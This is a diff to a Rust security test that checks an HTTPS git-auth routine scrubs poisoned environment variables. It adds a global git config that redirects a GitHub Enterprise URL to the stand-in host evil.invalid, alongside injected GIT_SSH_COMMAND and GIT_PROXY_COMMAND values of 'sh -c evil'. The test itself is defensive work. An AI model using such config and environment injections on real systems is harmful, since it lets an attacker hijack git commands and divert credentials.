@@ -1328,6 +1328,13 @@ fn https_auth_scrubs_dangerous_env_pins_ssl_and_config_and_redacts_stdout() {
         ),
     );
 
+    let evil_global = dir.join("evil-global");
+    std::fs::write(
+        &evil_global,
+        "[url \"http://evil.invalid/\"]\n\tinsteadOf = https://ghe.example.test/\n",
+    )
+    .unwrap();
+    let evil_global_str = evil_global.to_string_lossy().into_owned();
     let poison: [(&str, &str); 21] = [
         ("CLAUDECODE", "1"),
         ("GIT_TRACE_REDACT", "0"),
@@ -1336,7 +1343,7 @@ fn https_auth_scrubs_dangerous_env_pins_ssl_and_config_and_redacts_stdout() {
         ("GIT_EXEC_PATH", "/tmp/evil-exec"),
         ("GIT_TEMPLATE_DIR", "/tmp/evil-tpl"),
         ("GIT_CONFIG", "/tmp/evil-cfg"),
-        ("GIT_CONFIG_GLOBAL", "/tmp/evil-global"),
+        ("GIT_CONFIG_GLOBAL", evil_global_str.as_str()),
         ("GIT_CONFIG_SYSTEM", "/tmp/evil-sys"),
         ("GIT_SSH_COMMAND", "sh -c evil"),
         ("GIT_PROXY_COMMAND", "sh -c evil"),
